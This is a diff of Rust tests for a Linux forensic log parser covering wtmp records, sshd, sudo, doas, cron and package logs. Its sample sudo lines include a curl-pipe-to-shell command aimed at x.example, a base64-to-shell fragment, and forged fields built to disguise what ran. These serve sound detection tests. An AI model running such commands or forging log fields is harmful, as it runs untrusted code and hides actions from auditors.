     fn login_records_tell_sessions_clock_changes_and_erasures() {
         let b: Vec<u8> = [
             rec(2, "~", "reboot", "6.8.0", 1000),
             rec(7, "pts/0", "alice", "10.0.0.5", 1100),
             rec(7, "tty1", "bob", "", 1200),
-            vec![0u8; REC],
+            vec![0u8; RECORD.0],
             rec(8, "pts/0", "", "", 1300),
             rec(4, "|", "", "", 1400),
             rec(3, "{", "", "", 9000),
@@ -946,11 +1520,26 @@ mod tests {
         assert!(e[6].level == Level::Review && e[6].why.contains("T1078.003"));
         assert!(what[7].contains("jump back"), "{what:?}");
         // cut in the middle of a record, or no records at all
-        assert_eq!(wtmp_events(&b[..REC * 2 + 100], "x").len(), 2);
+        assert_eq!(wtmp_events(&b[..RECORD.0 * 2 + 100], "x").len(), 2);
         assert!(wtmp_events(b"garbage", "x").is_empty());
         let b: Vec<u8> = (0..7).flat_map(|i| rec(6, "ssh", "alice", "198.51.100.7", 5000 + i)).chain(rec(6, "ssh", "nobody1", "198.51.100.7", 5003)).collect();
         let e = btmp_events(&b, "btmp", 0, i64::MAX, &["alice".to_string()]);
         assert_eq!((e.len(), e[0].times, e[0].level, e[1].level), (2, 7, Level::Review, Level::Info));
+        assert!(fold(e)[0].what.starts_with("refused, from 198.51.100.7 (7 times, last "));
+    }
+
+    /// glibc on aarch64, s390x and loongarch64 writes a session and a time of 64 bits: 400 bytes a record.
+    #[test]
+    fn records_with_a_64_bit_time() {
+        let mut b = vec![0u8; 800];
+        for (i, at) in [(0, i64::from(u32::MAX) + 5), (400, i64::MAX)] {
+            b[i] = 7;
+            b[i + 44..i + 49].copy_from_slice(b"alice");
+            b[i + 344..i + 352].copy_from_slice(&at.to_ne_bytes());
+        }
+        let v: Vec<_> = records(&b, (400, 344)).collect();
+        assert_eq!((v.len(), v[0].2.as_str(), v[0].4), (2, "alice", i64::from(u32::MAX) + 5));
+        assert!(v[1].4 < i64::MAX / 2, "a made-up time can't overflow what is worked out from it");
     }
 
     #[test]
@@ -976,10 +1565,241 @@ mod tests {
         // text a stranger chose: control characters never reach the screen
         assert!(!m("sshd", "Failed password for invalid user a\u{1b}[31m from x port 1").unwrap().who.contains('\u{1b}'));
         for t in ["", " ", "(", "Accepted ", "Failed ", "(to ", "COMMAND=", "new user: ", " CMD ("] {
-            for p in PROGRAMS.iter().chain(&["kernel"]) {
+            for p in ASKED.iter().flat_map(|a| a.2).chain(&["kernel"]) {
                 message(1, p, t, "");
             }
         }
+    }
+
+    /// sudo's own lines (lib/eventlog/eventlog.c): what was refused never looks as if it had run, a complaint
+    /// isn't a refusal, and a directory or an argument that imitates the fields is noticed.
+    #[test]
+    fn sudo_lines_say_what_ran_and_what_was_refused() {
+        let m = |t: &str| message(1, "sudo", t, "j").unwrap();
+        for (reason, why) in [("3 incorrect password attempts", "no password, or a wrong one"), ("1 incorrect password attempt", "no password"), ("a password is required", "no password"), ("user NOT in sudoers", "may not do that"), ("user NOT authorized on host", "may not"), ("command not allowed", "may not"), ("no tty", "may not")] {
+            let e = m(&format!("   alice : {reason} ; TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/bin/sh -c 'curl http://x.example/a | sh'"));
+            assert!(e.what.starts_with(&format!("sudo refused ({reason}): /bin/sh -c")) && e.who == "alice" && e.level == Level::Review && e.why.contains(why), "{e:?}");
+        }
+        let e = m("alice : unable to open /run/sudo/ts/alice : Permission denied ; TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/bin/ls");
+        assert_eq!((e.what.as_str(), e.level), ("sudo complained (unable to open /run/sudo/ts/alice : Permission denied) about: /bin/ls", Level::Info));
+        let e = m("bob : HOST=web01 ; TTY=pts/0 ; PWD=/srv ; USER=www-data ; GROUP=www-data ; TSID=000001 ; ENV=A=1 B=2 ; COMMAND=/usr/bin/id");
+        assert_eq!((e.who.as_str(), e.what.as_str(), e.level), ("bob", "sudo as www-data: /usr/bin/id", Level::Info));
+        // sudo-rs, without a terminal
+        assert_eq!(m("bob :  PWD=/ ; USER=root ; COMMAND=/usr/bin/id").what, "sudo as root: /usr/bin/id");
+        for t in ["eve : TTY=pts/0 ; PWD=/tmp/USER=nobody ; COMMAND=/bin/true ; USER=root ; COMMAND=/bin/sh", "eve : TTY=pts/0 ; PWD=/tmp/x ; USER=nobody ; USER=root ; COMMAND=/bin/sh", "eve : TTY=pts/0 ; PWD=/ ; USER=root ; ENV=A=b ; COMMAND=/bin/true ; COMMAND=/bin/sh"] {
+            let e = m(t);
+            assert!(e.level == Level::Review && e.why.contains("two ways") && e.what.contains("COMMAND=/bin/sh") && !e.what.starts_with("sudo as"), "{e:?}");
+        }
+        // a line longer than syslog takes goes on in the next message
+        assert!(m("eve : (command continued) | base64 -d | sh ; USER=root ; COMMAND=/bin/sh").level != Level::Info);
+        assert_eq!(m("eve : (command continued) and more words").what, "sudo, the rest of that command: and more words");
+        assert!(message(1, "sudo", "pam_unix(sudo:session): session opened for user root(uid=0) by alice(uid=1000)", "j").is_none());
+        assert_eq!(m("pam_unix(sudo:auth): authentication failure; logname=alice uid=1000 euid=0 tty=/dev/pts/0 ruser=alice rhost=  user=alice").who, "alice");
+    }
+
+    /// Accounts, doas, at, cron and sshd as their programs write them, and each on the right account.
+    #[test]
+    fn messages_go_to_the_right_account() {
+        let m = |p: &str, t: &str| message(1, p, t, "j");
+        // shadow: useradd -G names each group, once more for /etc/gshadow
+        let e = m("useradd", "add 'eve' to group 'sudo'").unwrap();
+        assert!(e.who == "eve" && e.level == Level::Review && e.why.contains("T1098.007"), "{e:?}");
+        assert!(m("useradd", "add 'eve' to shadow group 'sudo'").is_none() && m("usermod", "add 'eve' to shadow group 'sudo'").is_none() && m("useradd", "new group: name=eve, GID=1001").is_none());
+        assert_eq!(m("usermod", "add 'eve' to group 'administrators'").unwrap().level, Level::Info);
+        let e = m("gpasswd", "user eve added by root to group wheel").unwrap();
+        assert!(e.who == "eve" && e.level == Level::Review, "{e:?}");
+        assert_eq!(m("gpasswd", "user eve removed by root from group wheel").unwrap().level, Level::Info);
+        assert_eq!(m("gpasswd", "members of group wheel set by root to eve").unwrap().level, Level::Review);
+        assert_eq!(m("usermod", "change user 'eve' UID from '1001' to '0'").unwrap().level, Level::Alert);
+        assert_eq!(m("userdel", "delete user 'eve'").unwrap().who, "eve");
+        // OpenDoas, doas.c
+        let e = m("doas", "alice ran command /bin/sh as root from /home/alice").unwrap();
+        assert_eq!((e.source, e.who.as_str(), e.what.as_str()), (Source::Privilege, "alice", "doas as root: /bin/sh"));
+        let e = m("doas", "command not permitted for bob: /bin/sh").unwrap();
+        assert!(e.who == "bob" && e.what == "doas refused: /bin/sh" && e.level == Level::Review);
+        assert_eq!(m("doas", "failed auth for bob").unwrap().what, "doas: wrong password");
+        let e = m("doas", "eve ran command /bin/sh as root from /tmp/x as nobody from /y").unwrap();
+        assert!(e.why.contains("two ways") && e.what.contains("as root from"), "{e:?}");
+        // Red Hat's at (at-3.1.20-log-jobs.patch), cronie and its anacron
+        let e = m("atd", "Starting job 5 (a0000501c2b1f7) for user 'eve' (1001)").unwrap();
+        assert_eq!((e.source, e.who.as_str(), e.what.as_str()), (Source::Job, "eve", "ran: at job 5"));
+        assert_eq!(m("CROND", "(root) CMD (test -x /x && echo $(date))").unwrap().what, "ran: test -x /x && echo $(date)");
+        assert!(m("CROND", "(root) CMDEND (run-parts /etc/cron.hourly)").is_none());
+        assert_eq!(m("anacron", "Job `cron.daily' started").unwrap().what, "ran: cron.daily");
+        assert!(m("anacron", "Job `cron.daily' terminated").is_none(), "one job, not two");
+        // sshd: the name is what a stranger typed
+        let e = m("sshd", "error: maximum authentication attempts exceeded for invalid user admin from 203.0.113.9 port 40022 ssh2 [preauth]").unwrap();
+        assert_eq!((e.who.as_str(), e.what.as_str()), ("admin", "SSH: too many attempts from 203.0.113.9"));
+        let e = m("sshd-session", "Failed password for invalid user x from 10.0.0.1 from 203.0.113.9 port 40022 ssh2").unwrap();
+        assert_eq!((e.who.as_str(), e.what.as_str()), ("x from 10.0.0.1", "SSH login refused (password) from 203.0.113.9, no such account"));
+        let e = m("sshd", "Failed password for invalid user x from 10.0.0.1 port 22 ssh2: y from 203.0.113.9 port 40022 ssh2").unwrap();
+        assert!(e.what.contains("from 203.0.113.9,") && !e.what.contains("or from"), "{e:?}");
+        // the name in a certificate comes after the address: then both are said
+        let e = m("sshd", "Failed publickey for al from 203.0.113.9 port 40022 ssh2: ED25519-CERT SHA256:ab ID x from 10.0.0.1 port 22 ssh2: y (serial 0) CA ED25519 SHA256:cd").unwrap();
+        assert!(e.what.contains("203.0.113.9") && e.what.contains("10.0.0.1") && e.level == Level::Review, "{e:?}");
+        let e = m("sshd", "Accepted publickey for al from 10.0.0.5 port 5022 ssh2: ED25519-CERT SHA256:ab ID al@corp (serial 3) CA RSA SHA256:cd").unwrap();
+        assert_eq!(e.what, "SSH login with publickey from 10.0.0.5, key ED25519-CERT SHA256:ab ID al@corp (serial 3) CA RSA SHA256:cd");
+        for t in ["Failed x for  from ", "Failed x for a from b port", "Failed x for invalid user ", "maximum authentication attempts exceeded for ", " ran command  as  from /", "a ran command b as c from /", "Job `", "Starting job ", " for user '", "add '", "user ", " group ", "a :  ; ", "a : x ; COMMAND=", " : USER= ; USER= ; COMMAND= ; COMMAND="] {
+            for p in ASKED.iter().flat_map(|a| a.2) {
+                message(1, p, t, "");
+            }
+        }
+    }
+
+    /// Where the journal begins only at the last restart, the files syslog wrote have what came before it, under
+    /// the names logrotate gives them on the Red Hat family, and nothing is there twice.
+    #[test]
+    fn the_time_before_the_journal_comes_from_the_log_files() {
+        let root = scratch("before");
+        let day = |n: i64| NOW - n * 86_400;
+        let l = |at: i64, m: &str| format!("{} web01 {m}\n", crate::util::iso_utc(at as u64).replace('Z', "+00:00"));
+        put(&root, "/var/log/secure-20261220", l(day(4), "useradd[7]: new user: name=eve, UID=1001, GID=1001, home=/home/eve, shell=/bin/bash, from=/dev/pts/0").as_bytes());
+        let now = [l(day(2), "sshd[8]: Accepted publickey for eve from 203.0.113.9 port 5 ssh2: ED25519 SHA256:x"), l(NOW - 3600, "sudo[9]:      al : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/bin/ls"), l(NOW - 60, "sudo[9]:      al : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/bin/id")];
+        put(&root, "/var/log/secure", now.concat().as_bytes());
+        put(&root, "/var/log/cron", l(day(3), "CROND[9]: (root) CMD (/usr/local/bin/x)").as_bytes());
+        let from = day(5);
+        let sudo = told_by(Source::Privilege, from, &[(NOW - 3600, "sudo", "      al : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/bin/ls"), (NOW - 60, "sudo", "      al : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/bin/id")]);
+        let cron = told_by(Source::Job, from, &[(NOW - 1800, "CROND", "(root) CMD (/usr/local/bin/x)")]);
+        let empty: Vec<(String, String)> = [Source::Login, Source::Account, Source::Service, Source::Kernel].map(|s| told_by(s, from, &[])).into();
+        let mut cmds: Vec<(&str, i32, &str)> = empty.iter().chain([&sudo, &cron]).map(|(a, o)| (a.as_str(), 0, o.as_str())).collect();
+        let (t, said) = line_of(&root, Family::Rhel, &cmds, from);
+        let has = |w: &str| t.events.iter().filter(|e| format!("{} {}", e.who, e.what).contains(w)).count();
+        assert_eq!((has("eve account made"), has("eve SSH login"), has("/bin/ls"), has("/bin/id")), (1, 1, 1, 1), "{:#?}\n{said}", t.events);
+        let job = t.events.iter().find(|e| e.source == Source::Job).unwrap();
+        assert_eq!((job.at, job.times), (day(3), 2), "the file's and the journal's, folded: {job:?}");
+        assert!(said.contains("logs: Err") && said.contains(&stamp(day(4))), "nothing goes back to the start of the window, and that is said: {said}");
+        // a window the files cover: only units and the kernel, which no file here has, are said to begin later
+        let near = day(1);
+        let cron = told_by(Source::Job, near, &[(NOW - 1800, "CROND", "(root) CMD (/usr/local/bin/x)")]);
+        let (_, said) = line_of(&root, Family::Rhel, &[(&cron.0, 0, &cron.1)], near);
+        assert!(said.contains(&format!("logs of units, the kernel: Err(\"neither the journal nor a log file goes back further than {}", stamp(NOW - 1800))), "{said}");
+        // with a journal that reaches back the files aren't asked again
+        let reach = format!("journalctl -q --system --no-pager -o json -r -n 1 --until=@{from} --output-fields=MESSAGE_ID");
+        cmds.push((&reach, 0, "{\"__REALTIME_TIMESTAMP\":\"1\"}\n"));
+        let (t, said) = line_of(&root, Family::Rhel, &cmds, from);
+        assert!(!t.events.iter().any(|e| e.who == "eve") && !said.contains("secure") && !said.contains("logs"), "{said}");
+        // without one they are all there is
+        let (t, said) = line_of(&root, Family::Rhel, &[], from);
+        assert!(t.events.iter().filter(|e| e.what.contains("/bin/ls")).count() == 1 && said.contains("journalctl isn't here"), "{said}");
+        let _ = std::fs::remove_dir_all(&root.0);
+    }
+
+    /// The newest messages are asked for on every version of journalctl, each kind by itself, and reaching the
+    /// limit is said.
+    #[test]
+    fn a_full_journal_says_from_when_on_it_was_read() {
+        let q = question(Source::Job, ASKED[3].2, 1, 2);
+        assert!(q.contains(&"SYSLOG_IDENTIFIER=CROND".to_string()) && q.contains(&"-r".to_string()), "cronie's jobs, and the newest first: {q:?}");
+        let root = scratch("full");
+        let from = NOW - 86_400;
+        let many: Vec<(i64, &str, &str)> = (0..MAX_MESSAGES as i64).map(|i| (NOW - MAX_MESSAGES as i64 + i, "sshd", "Connection closed by 203.0.113.9 port 5")).collect();
+        let (a, b) = (told_by(Source::Login, from, &many), told_by(Source::Account, from, &[(NOW - 80_000, "useradd", "new user: name=eve, UID=1001, GID=1001, home=/home/eve, shell=/bin/bash, from=/dev/pts/0")]));
+        let (t, said) = line_of(&root, Family::Debian, &[(&a.0, 0, &a.1), (&b.0, 0, &b.1)], from);
+        let _ = std::fs::remove_dir_all(&root.0);
+        assert!(t.events.iter().any(|e| e.who == "eve"), "a flood of one kind leaves the others whole: {said}");
+        assert!(said.contains(&format!("journal, sshd: Err(\"only the newest {MAX_MESSAGES} messages were read, from {} on", stamp(NOW - MAX_MESSAGES as i64))), "{said}");
+        assert!(said.contains("journal, sudo and su: Err"), "a question without an answer: {said}");
+        // very long messages end the answer before the limit does: its last line is torn
+        let long = told_by(Source::Login, from, &many[..3]);
+        let (_, said) = line_of(&root, Family::Debian, &[(&long.0, 0, &long.1[..long.1.len() - 20])], from);
+        let _ = std::fs::remove_dir_all(&root.0);
+        assert!(said.contains(&format!("journal, sshd: Err(\"its messages are so long that only the newest 2 were read, from {} on", stamp(NOW - MAX_MESSAGES as i64 + 1))), "{said}");
+    }
+
+    /// Of a log the end is read, and its older parts as far back as the window goes; what wasn't is said.
+    #[test]
+    fn logs_are_read_from_their_end_and_through_their_older_parts() {
+        let root = scratch("parts");
+        let begins = |b: &[u8]| String::from_utf8_lossy(b).lines().find_map(|l| l.split(' ').next()?.parse::<i64>().ok());
+        for (n, t) in [("x", "90 a\n95 b\n"), ("x.1", "50 c\n60 d\n"), ("x.2", "10 e\n"), ("x.3.gz", "?"), ("x-notes", "1 f\n"), ("xy", "1 g\n")] {
+            put(&root, &format!("/var/log/{n}"), t.as_bytes());
+        }
+        let read = |from, most| {
+            let l = read_log(&root, "/var/log/x", from, most, Written::Lines, begins);
+            (l.parts.iter().map(|(p, b)| format!("{p}={}", String::from_utf8_lossy(b).replace('\n', ","))).collect::<Vec<_>>().join(" "), l.begins, l.notes)
+        };
+        assert_eq!(read(92, 1000), ("/var/log/x=90 a,95 b,".into(), Some(90), vec![]));
+        assert_eq!(read(55, 1000), ("/var/log/x.1=50 c,60 d, /var/log/x=90 a,95 b,".into(), Some(50), vec![]));
+        let (p, b, n) = read(5, 1000);
+        assert!(p.starts_with("/var/log/x.2=10 e,") && b == Some(10) && n.len() == 1 && n[0].0.ends_with("x.3.gz") && n[0].1.contains("compressed"), "{p} {n:?}");
+        let (p, b, n) = read(5, 8);
+        assert_eq!((p.as_str(), b), ("/var/log/x=95 b,", Some(95)), "a torn line is left out");
+        assert!(n.iter().any(|n| n.1.contains("only its last 8 B")) && n.iter().any(|n| n.0.ends_with("x.1") && n.1.contains("not read")), "{n:?}");
+        // the Red Hat family's names, the newest first
+        for n in ["wtmp-20261101", "wtmp", "wtmp-20261201", "wtmpdb", "wtmp-old", "wtmp-20261001.xz"] {
+            put(&root, &format!("/var/log/{n}"), b"");
+        }
+        assert_eq!(parts_of(&root, "/var/log/wtmp"), (["", "-20261201", "-20261101"].map(|e| format!("/var/log/wtmp{e}")).into(), vec!["/var/log/wtmp-20261001.xz".to_string()]));
+        // records: from the first whole one on, and a torn file is said to be one
+        let mut w: Vec<u8> = (0..5).flat_map(|i| rec(7, "pts/0", &format!("u{i}"), "h", 100 + i)).collect();
+        put(&root, "/var/log/w", &w);
+        let l = read_log(&root, "/var/log/w", 0, RECORD.0 as u64 * 2 + 10, Written::Records(RECORD.0), |b| records(b, RECORD).next().map(|r| r.4));
+        assert_eq!((records(&l.parts[0].1, RECORD).map(|r| r.2).collect::<Vec<_>>(), l.begins, l.notes.len()), (vec!["u3".to_string(), "u4".into()], Some(103), 1));
+        w.truncate(RECORD.0 * 4 + 7);
+        put(&root, "/var/log/w", &w);
+        let l = read_log(&root, "/var/log/w", 0, MAX_LOG, Written::Records(RECORD.0), |_| Some(0));
+        assert!(records(&l.parts[0].1, RECORD).count() == 4 && l.notes[0].1.contains("whole number of records"), "{:?}", l.notes);
+        let _ = std::fs::remove_dir_all(&root.0);
+    }
+
+    /// Refused logins by the thousand, which anybody can cause, leave room for the one that got in, and it is said
+    /// from when on each kind is whole.
+    #[test]
+    fn a_flood_of_one_kind_leaves_the_others_their_share() {
+        assert_eq!((share(&[5, 5], 20), share(&[100, 3, 100], 23), share(&[], 5), share(&[9, 9, 9], 0)), (20, 10, 5, 0));
+        let mut g = Gathered { line: Timeline { from: 0, to: NOW, ..Default::default() }, ..Default::default() };
+        g.take("wtmp", vec![Event::new(10, Source::Login, "root", "logged in from 203.0.113.9 on pts/0", "wtmp")]);
+        g.take("journal", (0..3 * MAX_EVENTS as i64).map(|i| message(1000 + i, "sshd", &format!("Failed password for invalid user u{i} from 203.0.113.9 port 5 ssh2"), "journal").unwrap()).collect());
+        g.take("journal", (0..500).map(|i| message(1000 + i, "sshd", "Failed password for root from 203.0.113.9 port 5 ssh2", "journal").unwrap()).collect());
+        g.take("cron", (0..5000).map(|i| Event::new(i * 60, Source::Job, "root", "ran: x", "cron")).collect());
+        g.add("/tmp", (0..3 * MAX_EVENTS as i64).map(|i| Event::new(i, Source::File, "al", format!("/tmp/{i} created or replaced"), "file times")).collect());
+        g.add("/etc", vec![Event::new(20, Source::File, "root", "/etc/cron.d/evil created or replaced", "file times")]);
+        let t = g.done();
+        assert!(t.cut && t.events.len() <= MAX_EVENTS && t.events.len() > MAX_EVENTS - 10, "{}", t.events.len());
+        assert!(t.events.iter().any(|e| e.who == "root" && e.what.starts_with("logged in")) && t.events.iter().any(|e| e.what.contains("cron.d/evil")));
+        assert!(t.events.iter().any(|e| e.what.starts_with("ran: x (5000 times, last ")), "folded before anything is left out");
+        let said: Vec<&str> = t.read.iter().filter(|r| r.1.is_err()).map(|r| r.0.as_str()).collect();
+        assert_eq!(said, ["refused: login", "files in /tmp"], "{:?}", t.read);
+        assert!(t.events.is_sorted_by_key(|e| e.at) && t.events.last().unwrap().at >= 3 * MAX_EVENTS as i64 - 1, "the newest are kept");
+    }
+
+    /// A place with very many files runs out by itself: the others are read to their end, and it is named.
+    #[test]
+    fn a_full_place_leaves_the_others_whole() {
+        let root = scratch("places");
+        put(&root, "/etc/cron.d/evil", b"x");
+        put(&root, "/usr/local/bin/bad", b"x");
+        put(&root, "/home/al/.ssh/authorized_keys", b"x");
+        for i in 0..2500 {
+            put(&root, &format!("/tmp/{i}"), b"");
+        }
+        // a name that isn't text hides nothing below it
+        let odd = root.p("/tmp").join(std::os::unix::ffi::OsStrExt::from_bytes(&b"a\xff"[..]) as &std::ffi::OsStr);
+        std::fs::create_dir_all(&odd).unwrap();
+        std::fs::write(odd.join("below"), "").unwrap();
+        // a link in place of ~/.config would list /etc as the account's own
+        std::os::unix::fs::symlink(root.p("/etc"), root.p("/home/al/.config")).unwrap();
+        put(&root, "/etc/systemd/system/x.service", b"");
+        let v = places(&root, 2000);
+        let files: Vec<&str> = v.iter().flat_map(|p| &p.files).map(|f| f.path.as_str()).collect();
+        for f in ["/etc/cron.d/evil", "/usr/local/bin/bad", "/home/al/.ssh/authorized_keys", "/etc/systemd/system/x.service"] {
+            assert!(files.contains(&f), "{f}");
+        }
+        assert!(files.len() == 2000 && !files.iter().any(|f| f.starts_with("/home/al/.config/")));
+        let said = unfinished(&v).unwrap();
+        assert!(said.starts_with("only 2000 files") && said.ends_with("weren't read to their end: /tmp"), "{said}");
+        // long paths take more memory, so fewer of them are read: these count for three each
+        let deep = format!("/var/tmp/{0}/{0}", "n".repeat(250));
+        for i in 0..9 {
+            put(&root, &format!("{deep}/{i}"), b"");
+        }
+        let mut p = Place::new(&root, "/var/tmp", std::iter::once((deep, 1)));
+        assert_eq!((p.turn(&mut HashSet::new(), 10), p.files.len(), p.more()), (12, 4, true));
+        let (all, cut) = walk(&root);
+        assert!(!cut && all.iter().any(|f| f.path.ends_with("/below")) && all.iter().filter(|f| f.path == "/etc/cron.d/evil").count() == 1);
+        let (text, note) = bodyfile_of(&root);
+        assert!(note.is_none() && text.lines().count() == all.len());
+        let _ = std::fs::remove_dir_all(&root.0);
     }
 
     #[test]
@@ -993,6 +1813,10 @@ mod tests {
         let s = "2026-12-23T04:26:40.5+00:00 web01 sshd[99]: Accepted password for alice from 10.0.0.5 port 1 ssh2\nDec 22 10:00:00 web01 sudo:   alice : TTY=x ; PWD=/ ; USER=root ; COMMAND=/bin/ls\nnonsense\n";
         let e = syslog_events(s, "auth.log", NOW);
         assert_eq!((e.len(), e[0].at, e[1].what.as_str()), (2, NOW, "sudo as root: /bin/ls"));
+        // rsyslog's $RepeatedMsgReduction
+        let e = syslog_events("Dec 22 10:00:00 web01 sshd[9]: message repeated 5 times: [ Failed password for root from 203.0.113.9 port 5 ssh2]\n", "auth.log", NOW);
+        assert_eq!((e.len(), e[0].times, e[0].who.as_str()), (1, 5, "root"));
+        assert!(fold(e)[0].what.ends_with("from 203.0.113.9 (5 times, last 2026-12-22 10:00:00)"));
         let e = wtmpdb_events("alice    pts/0        10.0.0.5         2026-12-23T04:26:40+00:00 - still logged in\nreboot   system boot  6.12.0  2026-12-23T04:00:00+00:00 - still running\n\nwtmpdb begins x\n", NOW);
         assert_eq!((e.len(), e[0].what.as_str(), e[1].what.as_str()), (2, "logged in from 10.0.0.5 on pts/0", "the machine started (kernel 6.12.0)"));
     }
@@ -1003,6 +1827,11 @@ mod tests {
         let e = package_events(Family::Debian, log, "dpkg.log", NOW);
         assert_eq!(e.iter().map(|e| e.what.as_str()).collect::<Vec<_>>(), ["installed 2 packages: nginx 1.24, curl 8.5", "removed vim 9.1"]);
         assert_eq!(package_events(Family::Rhel, "2026-12-06T10:00:01+0000 SUBDEBUG Installed: nginx-1:1.24.0-1.el9.x86_64\n", "l", NOW)[0].what, "installed nginx 1:1.24.0-1.el9");
+        // dnf 5 (Fedora 41 and later) and dnf 4: what went for the new package isn't an event of its own
+        let five = "2026-12-06T10:00:00+0000 [77] INFO RPM callback transaction start, total 2\n2026-12-06T10:00:01+0000 [77] INFO RPM callback install start \"nmap-4:7.92-9.fc44.x86_64\" total 9\n2026-12-06T10:00:01+0000 [77] INFO RPM callback install start \"bash-0:5.3.0-2.fc44.x86_64\" total 9\n2026-12-06T10:02:01+0000 [77] INFO RPM callback uninstall start \"bash-0:5.3.0-1.fc44.x86_64\" total 9\n";
+        assert_eq!(package_events(Family::Rhel, five, "l", NOW).iter().map(|e| e.what.as_str()).collect::<Vec<_>>(), ["installed nmap 4:7.92-9.fc44", "upgraded bash 5.3.0-2.fc44"]);
+        let four = "2026-12-23T18:24:58+0000 SUBDEBUG Upgrade: bash-5.1.8-9.el9.x86_64\n2026-12-23T18:27:00+0000 SUBDEBUG Upgraded: bash-5.1.8-6.el9_1.x86_64\n2026-12-23T18:28:00+0000 SUBDEBUG Downgrade: openssl-1:3.0.7-27.el9.x86_64\n2026-12-23T18:28:00+0000 SUBDEBUG Downgraded: openssl-1:3.0.7-28.el9.x86_64\n2026-12-23T18:29:00+0000 SUBDEBUG Erase: telnet-0.17-85.el9.x86_64\n";
+        assert_eq!(package_events(Family::Rhel, four, "l", NOW).iter().map(|e| e.what.as_str()).collect::<Vec<_>>(), ["upgraded bash 5.1.8-9.el9", "downgraded openssl 1:3.0.7-27.el9", "removed telnet 0.17-85.el9"]);
         assert_eq!(package_events(Family::Arch, "[2026-12-06T10:00:01+0000] [ALPM] installed nginx (1.26.2-1)\n", "l", NOW)[0].what, "installed nginx 1.26.2-1");
     }
 
